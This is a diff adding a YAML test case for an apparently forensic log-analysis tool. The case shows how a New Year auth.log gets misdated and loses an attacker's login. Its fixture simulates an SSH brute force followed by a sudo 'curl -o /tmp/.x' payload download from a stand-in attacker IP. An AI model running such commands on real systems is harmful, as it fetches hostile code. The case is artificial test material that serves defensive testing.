@@ -1,0 +1,65 @@
+# Matrix case P4111-014: analyze_unix_auth attaches one year to every syslog
+# line (syslog omits it): assumed_year, else the year of time_window_start,
+# else the year of the file's mtime (__init__.py 2150-2194), and the response
+# does not say which year it used. For an auth.log that runs over New Year
+# this misdates one side of it. With no window the December lines get the
+# mtime year (2026) and land a year after the January lines; with a window
+# from 2025-12-31 to 2026-01-01 every line gets 2025, the January lines fall
+# before the window start and are dropped, the attacker's login with them.
+case_id: P4111-014
+problem: P4111
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: response
+level: mcp
+realism: common
+realism_ko: "auth.log는 보통 일주일 단위로 돌아가므로 연말연시 기록이 한 파일에 섞이는 일은 매년 생긴다. 새해 첫날 새벽은 사람이 적어 침입 시점으로도 자주 쓰인다."
+coverage: full
+summary: For an auth.log that runs from 31 December 2025 into 1 January 2026, analyze_unix_auth dates the December lines 2026-12-31 (the file's mtime year) with no window, and with a window 2025-12-31 to 2026-01-01 dates every line 2025 and drops the January lines, including the attacker's successful login, without saying which year it assumed.
+summary_ko: "연말연시가 섞인 auth.log에서 연도를 하나로만 붙인다. 기간을 주지 않으면 12월 기록이 2026년 12월로 가고, 연말연시 기간을 주면 1월 1일 기록이 기간 밖으로 빠진다."
+symptom_ko: "기간 없이 부르면 12월 31일 실패 기록이 `2026-12-31`로 나온다. 1월 1일 로그인보다 1년 뒤다. 2025-12-31부터 2026-01-01까지 기간을 주면 모든 줄에 2025년을 붙인다. 그래서 1월 1일 기록이 `2025-01-01`이 되어 버려지고 `ssh_accept_count`는 0이다. 어느 연도를 붙였는지는 응답에 없다."
+expected_ko: "연도가 바뀌는 지점을 보고 앞쪽 줄에 앞 해를 붙여야 한다. 그렇지 못하면 어떤 연도를 가정했는지 응답에 밝혀야 한다."
+impact_ko: "기간을 주면 새해 새벽의 로그인 성공이 결과에서 빠진다. 모델은 무차별 대입이 실패로 끝났다고 판단할 수 있다. 기간이 없으면 사건 순서가 1년 뒤집힌다."
+setup_ko: "웹 서버 auth.log에 12월 31일 밤 같은 IP의 SSH 비밀번호 실패 6번과 1월 1일 새벽 deploy 계정 로그인 성공을 넣었다. 파일 수정 시각은 마지막 줄을 쓴 2026-01-01이다."
+fixture:
+  - path: web01/var/log/auth.log
+    mtime: "2026-01-01T00:20:41Z"
+    text: |
+      Dec 31 23:41:02 web01 sshd[21877]: Failed password for deploy from 203.0.113.45 port 51122 ssh2
+      Dec 31 23:41:09 web01 sshd[21877]: Failed password for deploy from 203.0.113.45 port 51122 ssh2
+      Dec 31 23:41:15 web01 sshd[21879]: Failed password for deploy from 203.0.113.45 port 51130 ssh2
+      Dec 31 23:47:30 web01 sshd[21901]: Failed password for deploy from 203.0.113.45 port 51388 ssh2
+      Dec 31 23:47:36 web01 sshd[21901]: Failed password for deploy from 203.0.113.45 port 51388 ssh2
+      Dec 31 23:55:48 web01 sshd[21950]: Failed password for deploy from 203.0.113.45 port 51702 ssh2
+      Jan  1 00:12:03 web01 sshd[22010]: Accepted password for deploy from 203.0.113.45 port 52011 ssh2
+      Jan  1 00:12:03 web01 sshd[22010]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Jan  1 00:14:27 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -o /tmp/.x http://203.0.113.45/x
+      Jan  1 00:20:41 web01 sshd[22010]: pam_unix(sshd:session): session closed for user deploy
+steps:
+  - tool: analyze_unix_auth
+    note_ko: "결함 호출: 기간 없이 분석"
+    args:
+      auth_log_path: web01/var/log/auth.log
+  - tool: analyze_unix_auth
+    note_ko: "결함 호출: 연말연시 기간을 주고 분석"
+    args:
+      auth_log_path: web01/var/log/auth.log
+      time_window_start: "2025-12-31T00:00:00"
+      time_window_end: "2026-01-01T23:59:59"
+expect:
+  - step: 1
+    note_ko: "12월 31일 실패 기록에 2026년을 붙인다"
+    contains: "\"ts\": \"2026-12-31T23:41:02\""
+  - step: 1
+    note_ko: "1월 1일 로그인 성공은 2026-01-01이다"
+    contains: "\"ts\": \"2026-01-01T00:12:03\""
+  - step: 2
+    note_ko: "기간 안인 1월 1일 로그인 성공이 빠진다"
+    contains: "\"ssh_accept_count\": 0"
+  - step: 2
+    note_ko: "12월 기록은 2025년으로 남는다"
+    contains: "\"ts\": \"2025-12-31T23:41:02\""
+  - step: 2
+    note_ko: "로그인 성공이 빠져 생존자 판정도 없다"
+    contains: "\"brute_force_survivors\": []"
